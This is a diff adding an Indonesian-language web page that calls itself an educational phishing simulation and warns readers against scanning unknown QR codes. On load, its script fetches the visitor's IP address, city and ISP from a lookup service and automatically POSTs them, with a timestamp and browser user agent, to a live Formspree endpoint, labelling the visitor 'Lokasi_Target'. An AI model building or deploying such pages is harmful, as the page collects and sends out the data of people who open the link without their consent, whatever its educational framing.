@@ -1,0 +1,86 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Simulasi Keamanan Siber</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-[#12141d] text-gray-200 min-h-screen flex items-center justify-center p-4">
+
+    <div class="max-w-md w-full bg-[#1c1f2b] rounded-[2.5rem] p-8 border border-gray-800 shadow-2xl">
+        
+        <div class="text-center mb-6">
+            <h1 class="text-[#f87171] text-2xl font-bold leading-tight">Data Anda 'Bocor'?<br>Tenang, Ini Hanya Simulasi!..</h1>
+            <p class="text-[10px] text-gray-500 mt-2 tracking-widest uppercase italic">This is Only for Educational Purpose</p>
+        </div>
+
+        <div class="bg-blue-600/10 border border-blue-500/30 rounded-2xl p-4 mb-6 text-center">
+            <p id="jam" class="text-2xl font-mono font-bold text-white tracking-widest">00:00:00 WIB</p>
+        </div>
+
+        <div class="bg-green-500/10 border border-green-500/20 py-2 rounded-xl mb-6 flex items-center justify-center gap-2">
+            <div class="w-2 h-2 bg-green-500 rounded-full animate-pulse"></div>
+            <span class="text-green-500 text-[10px] font-bold uppercase tracking-tighter italic">Data synced successfully</span>
+        </div>
+
+        <div class="space-y-4 mb-8 text-sm text-left">
+            <div class="bg-[#12141d] p-4 rounded-2xl border border-gray-800">
+                <p class="text-gray-500 text-[10px] mb-1 font-bold">IPv4 Address Anda:</p>
+                <p id="ip" class="text-blue-400 font-mono italic">Mendeteksi...</p>
+            </div>
+            <div class="bg-[#12141d] p-4 rounded-2xl border border-gray-800">
+                <p class="text-gray-500 text-[10px] mb-1 font-bold">Perkiraan Lokasi:</p>
+                <p id="location" class="text-green-400 italic">Mencari...</p>
+            </div>
+            <div class="bg-[#12141d] p-4 rounded-2xl border border-gray-800">
+                <p class="text-gray-500 text-[10px] mb-1 font-bold uppercase">ISP / Jaringan:</p>
+                <p id="isp" class="text-purple-400 font-medium">Menganalisa...</p>
+            </div>
+        </div>
+
+        <div class="bg-yellow-500/5 p-4 rounded-2xl border border-yellow-500/20 text-[11px] text-gray-400 leading-relaxed">
+            <p><strong class="text-yellow-500 italic uppercase font-bold text-[12px]">⚠️ Edukasi:</strong><br>
+            Halaman ini adalah simulasi <b>Phishing</b>. Hanya dengan membuka link ini, browser Anda mengirimkan data teknis di atas ke pemilik web. Jangan asal scan QR Code asing!</p>
+        </div>
+    </div>
+
+    <script>
+        // Update Jam WIB Realtime
+        function updateClock() {
+            const now = new Intl.DateTimeFormat('id-ID', { 
+                timeZone: 'Asia/Jakarta', 
+                hour: '2-digit', minute: '2-digit', second: '2-digit', hour12: false 
+            }).format(new Date());
+            document.getElementById('jam').innerText = now + " WIB";
+        }
+        setInterval(updateClock, 1000);
+
+        // Ambil Data & Kirim Ke Email
+        async function captureAndSend() {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+                
+                document.getElementById('ip').innerText = data.ip;
+                document.getElementById('location').innerText = data.city + ", " + data.country_name;
+                document.getElementById('isp').innerText = data.org;
+
+                // Kirim otomatis menggunakan Endpoint ID kamu
+                fetch("https://formspree.io/f/xojjjygw", {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify({
+                        Waktu_Akses: new Date().toLocaleString('id-ID', {timeZone: 'Asia/Jakarta'}),
+                        Alamat_IP: data.ip,
+                        Lokasi_Target: data.city,
+                        Provider: data.org,
+                        Perangkat: navigator.userAgent
+                    })
+                });
+            } catch (e) { console.log("Error fetch data"); }
+        }
+        window.onload = () => { updateClock(); captureAndSend(); };
+    </script>
+</body>
+</html>
